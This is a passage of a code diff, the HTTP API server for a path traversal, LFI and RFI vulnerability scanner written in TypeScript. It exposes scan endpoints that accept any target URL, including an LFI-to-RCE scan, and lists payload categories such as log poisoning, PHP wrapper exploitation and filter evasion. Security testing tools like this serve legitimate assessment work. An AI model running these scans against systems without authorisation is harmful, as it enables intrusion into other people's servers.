+  1679→    const counts = {} as Record<PayloadCategory, number>;
+  1680→
+  1681→    for (const [category, payloads] of db.getAll()) {
+  1682→      counts[category] = payloads.length;
+  1683→    }
+  1684→
+  1685→    return counts;
+  1686→  }
+  1687→}
+  1688→
+  1689→// ============================================================================
+  1690→// HTTP API Server - Production Implementation
+  1691→// ============================================================================
+  1692→
+  1693→/**
+  1694→ * Start the production-ready Path Traversal Scanner API server
+  1695→ */
+  1696→function startServer(port: number = 3045): void {
+  1697→  const server = serve({
+  1698→    port,
+  1699→    async fetch(req: Request): Promise<Response> {
+  1700→      const url = new URL(req.url);
+  1701→
+  1702→      // CORS headers
+  1703→      const corsHeaders = {
+  1704→        'Access-Control-Allow-Origin': '*',
+  1705→        'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1706→        'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1707→        'Content-Type': 'application/json',
+  1708→      };
+  1709→
+  1710→      // Handle preflight
+  1711→      if (req.method === 'OPTIONS') {
+  1712→        return new Response(null, { status: 204, headers: corsHeaders });
+  1713→      }
+  1714→
+  1715→      try {
+  1716→        // Health check endpoint
+  1717→        if (url.pathname === '/health' || url.pathname === '/') {
+  1718→          return Response.json({
+  1719→            success: true,
+  1720→            data: {
+  1721→              service: 'Path Traversal / LFI / RFI Vulnerability Scanner',
+  1722→              version: '2.0.0',
+  1723→              status: 'healthy',
+  1724→              uptime: process.uptime(),
+  1725→              port,
+  1726→              endpoints: [
+  1727→                'GET /health - Health check',
+  1728→                'GET /api/categories - List payload categories',
+  1729→                'GET /api/payload-counts - Payload counts per category',
+  1730→                'POST /api/scan - Run full scan',
+  1731→                'POST /api/quick-scan - Quick scan (essential payloads)',
+  1732→                'POST /api/comprehensive - Comprehensive scan',
+  1733→                'POST /api/lfi-rce - LFI to RCE focused scan',
+  1734→                'POST /api/detect-os - Detect target OS',
+  1735→              ],
+  1736→              totalPayloads: new PayloadDatabase().getTotalCount(),
+  1737→            },
+  1738→            timestamp: new Date().toISOString(),
+  1739→          }, { headers: corsHeaders });
+  1740→        }
+  1741→
+  1742→        // List payload categories
+  1743→        if (url.pathname === '/api/categories') {
+  1744→          return Response.json({
+  1745→            success: true,
+  1746→            data: {
+  1747→              categories: Object.values(PayloadCategory),
+  1748→              descriptions: {
+  1749→                [PayloadCategory.BASIC_TRAVERSAL]: 'Standard ../ and ..\\ traversal sequences',
+  1750→                [PayloadCategory.URL_ENCODED]: 'Single URL-encoded traversal payloads (%2e%2e%2f)',
+  1751→                [PayloadCategory.DOUBLE_URL_ENCODED]: 'Double URL-encoded payloads for filter bypass',
+  1752→                [PayloadCategory.NULL_BYTE]: 'Null byte injection payloads for truncation attacks',
+  1753→                [PayloadCategory.UTF8_OVERLONG]: 'UTF-8 overlong encoding bypass payloads',
+  1754→                [PayloadCategory.WINDOWS_SPECIFIC]: 'Windows-specific path traversal payloads',
+  1755→                [PayloadCategory.LFI_TO_RCE]: 'LFI to Remote Code Execution payloads',
+  1756→                [PayloadCategory.PHP_WRAPPERS]: 'PHP wrapper exploitation payloads',
+  1757→                [PayloadCategory.COMMON_TARGETS]: 'Common sensitive file targets',
+  1758→                [PayloadCategory.LOG_POISONING]: 'Log poisoning/injection payloads',
+  1759→                [PayloadCategory.ENCODING_BYPASS]: 'Various encoding bypass techniques',
+  1760→                [PayloadCategory.FILTER_EVASION]: 'Advanced filter evasion payloads',
+  1761→              },
+  1762→            },
+  1763→            timestamp: new Date().toISOString(),
+  1764→          }, { headers: corsHeaders });
+  1765→        }
+  1766→
+  1767→        // Get payload counts
+  1768→        if (url.pathname === '/api/payload-counts') {
+  1769→          return Response.json({
+  1770→            success: true,
+  1771→            data: PathTraversalScanner.getPayloadCounts(),
+  1772→            total: new PayloadDatabase().getTotalCount(),
+  1773→            timestamp: new Date().toISOString(),
+  1774→          }, { headers: corsHeaders });
+  1775→        }
+  1776→
+  1777→        // Run full scan
+  1778→        if (url.pathname === '/api/scan' && req.method === 'POST') {
+  1779→          const body = await req.json() as ScannerConfig;
+  1780→
+  1781→          if (!body.targetUrl) {
+  1782→            return Response.json({
+  1783→              success: false,
+  1784→              error: 'targetUrl is required',
+  1785→              timestamp: new Date().toISOString(),
+  1786→            }, { status: 400, headers: corsHeaders });
+  1787→          }
+  1788→
+  1789→          console.log(`[Path Traversal Scanner] Starting full scan on: ${body.targetUrl}`);
+  1790→
+  1791→          const scanner = new PathTraversalScanner(body);
+  1792→          const result = await scanner.scan();
+  1793→          const report = scanner.generateVulnerabilities(result);
+  1794→
+  1795→          console.log(`[Path Traversal Scan Complete] Tested ${result.totalPayloadsTested} payloads, found ${result.vulnerabilitiesFound} vulnerabilities`);
+  1796→
+  1797→          return Response.json({
+  1798→            success: true,
+  1799→            data: {
+  1800→              scan: result,
+  1801→              vulnerabilities: report,
+  1802→              totalVulnerabilities: report.length,
+  1803→            },
+  1804→            timestamp: new Date().toISOString(),
+  1805→          }, { headers: corsHeaders });
+  1806→        }
+  1807→
+  1808→        // Quick scan
+  1809→        if (url.pathname === '/api/quick-scan' && req.method === 'POST') {
+  1810→          const body = await req.json() as ScannerConfig;
+  1811→
+  1812→          if (!body.targetUrl) {
+  1813→            return Response.json({
+  1814→              success: false,
+  1815→              error: 'targetUrl is required',
+  1816→              timestamp: new Date().toISOString(),
+  1817→            }, { status: 400, headers: corsHeaders });
+  1818→          }
+  1819→
+  1820→          console.log(`[Path Traversal Scanner] Starting quick scan on: ${body.targetUrl}`);
+  1821→
+  1822→          const scanner = new PathTraversalScanner(body);
+  1823→          const result = await scanner.quickScan();
+  1824→          const report = scanner.generateVulnerabilities(result);
+  1825→
+  1826→          return Response.json({
+  1827→            success: true,
+  1828→            data: {
+  1829→              scan: result,
+  1830→              vulnerabilities: report,
+  1831→              totalVulnerabilities: report.length,
+  1832→            },
+  1833→            timestamp: new Date().toISOString(),
+  1834→          }, { headers: corsHeaders });
+  1835→        }
+  1836→
+  1837→        // Comprehensive scan
+  1838→        if (url.pathname === '/api/comprehensive' && req.method === 'POST') {
+  1839→          const body = await req.json() as ScannerConfig;
+  1840→
+  1841→          if (!body.targetUrl) {
+  1842→            return Response.json({
+  1843→              success: false,
+  1844→              error: 'targetUrl is required',
+  1845→              timestamp: new Date().toISOString(),
+  1846→            }, { status: 400, headers: corsHeaders });
+  1847→          }
+  1848→
+  1849→          const scanner = new PathTraversalScanner(body);
+  1850→          const result = await scanner.comprehensiveScan();
+  1851→          const report = scanner.generateVulnerabilities(result);
+  1852→
+  1853→          return Response.json({
+  1854→            success: true,
+  1855→            data: {
+  1856→              scan: result,
+  1857→              vulnerabilities: report,
+  1858→              totalVulnerabilities: report.length,
+  1859→            },
+  1860→            timestamp: new Date().toISOString(),
+  1861→          }, { headers: corsHeaders });
+  1862→        }
+  1863→
+  1864→        // LFI to RCE focused scan
+  1865→        if (url.pathname === '/api/lfi-rce' && req.method === 'POST') {
+  1866→          const body = await req.json() as ScannerConfig;
+  1867→
+  1868→          if (!body.targetUrl) {
+  1869→            return Response.json({
+  1870→              success: false,
+  1871→              error: 'targetUrl is required',
+  1872→              timestamp: new Date().toISOString(),
+  1873→            }, { status: 400, headers: corsHeaders });
+  1874→          }
+  1875→
+  1876→          console.log(`[Path Traversal Scanner] Starting LFI-to-RCE scan on: ${body.targetUrl}`);
+  1877→
+  1878→          const scanner = new PathTraversalScanner(body);
+  1879→          const result = await scanner.lfiToRceScan();
+  1880→          const report = scanner.generateVulnerabilities(result);
+  1881→
+  1882→          return Response.json({
+  1883→            success: true,
+  1884→            data: {
+  1885→              scan: result,
+  1886→              vulnerabilities: report,
+  1887→              totalVulnerabilities: report.length,
+  1888→            },
+  1889→            timestamp: new Date().toISOString(),
+  1890→          }, { headers: corsHeaders });
+  1891→        }
+  1892→
+  1893→        // Detect target OS
+  1894→        if (url.pathname === '/api/detect-os' && req.method === 'POST') {
+  1895→          const body = await req.json() as { targetUrl: string };
+  1896→
+  1897→          if (!body.targetUrl) {
+  1898→            return Response.json({
+  1899→              success: false,
+  1900→              error: 'targetUrl is required',
+  1901→              timestamp: new Date().toISOString(),
+  1902→            }, { status: 400, headers: corsHeaders });
+  1903→          }
+  1904→
+  1905→          const scanner = new PathTraversalScanner({ targetUrl: body.targetUrl });
+  1906→          const os = await scanner['detectTargetOS']();
+  1907→
+  1908→          return Response.json({
+  1909→            success: true,
+  1910→            data: {
+  1911→              targetOS: os,
+  1912→              recommendations: os === TargetOS.UNKNOWN
+  1913→                ? 'Could not determine OS. Consider running full scan with both Unix and Windows payloads.'
+  1914→                : `Detected ${os} target. Optimizing payloads accordingly.`,
+  1915→            },
+  1916→            timestamp: new Date().toISOString(),
+  1917→          }, { headers: corsHeaders });
+  1918→        }
+  1919→
+  1920→        // 404 for unknown routes
+  1921→        return Response.json({
+  1922→          success: false,
+  1923→          error: 'Endpoint not found',
+  1924→          availableEndpoints: [
+  1925→            'GET /health',
+  1926→            'GET /api/categories',
+  1927→            'GET /api/payload-counts',
+  1928→            'POST /api/scan',
+  1929→            'POST /api/quick-scan',
+  1930→            'POST /api/comprehensive',
+  1931→            'POST /api/lfi-rce',
+  1932→            'POST /api/detect-os',
+  1933→          ],
+  1934→          timestamp: new Date().toISOString(),
+  1935→        }, { status: 404, headers: corsHeaders });
+  1936→
+  1937→      } catch (error) {
+  1938→        console.error('[Path Traversal Server Error]', error);
+  1939→        return Response.json({
+  1940→          success: false,
+  1941→          error: error instanceof Error ? error.message : 'Internal server error',
+  1942→          timestamp: new Date().toISOString(),
+  1943→        }, { status: 500, headers: corsHeaders });
+  1944→      }
+  1945→    },
+  1946→  });
+  1947→
+  1948→  console.log(`
+  1949→╔═══════════════════════════════════════════════════════════════╗
+  1950→║     Path Traversal / LFI / RFI Vulnerability Scanner         ║
+  1951→║                                                               ║
+  1952→║     Version: 2.0.0 Production Ready                           ║
+  1953→║     Port: ${port.toString().padEnd(47)}║
+  1954→║     Total Payloads: ${new PayloadDatabase().getTotalCount().toString().padEnd(43)}║
+  1955→║                                                               ║
+  1956→║     Endpoints:                                                ║
+  1957→║     GET  /health           - Service health                   ║
+  1958→║     GET  /api/categories   - List payload categories          ║
+  1959→║     GET  /api/payload-counts - Payload statistics             ║
+  1960→║     POST /api/scan          - Full vulnerability scan         ║
+  1961→║     POST /api/quick-scan    - Quick scan                      ║
+  1962→║     POST /api/comprehensive - Comprehensive scan              ║
+  1963→║     POST /api/lfi-rce       - LFI to RCE scan                 ║
+  1964→║     POST /api/detect-os     - Detect target OS               ║
+  1965→╚═══════════════════════════════════════════════════════════════╝
+  1966→  `);
+  1967→}
+  1968→
+  1969→// Start server when run directly
+  1970→const PORT = parseInt(process.env.PORT || '3045', 10);
+  1971→startServer(PORT);
+  1972→
+  1973→// Keep the process alive
+  1974→setInterval(() => {}, 1000);
+  1975→
+  1976→export default startServer;
+  1977→
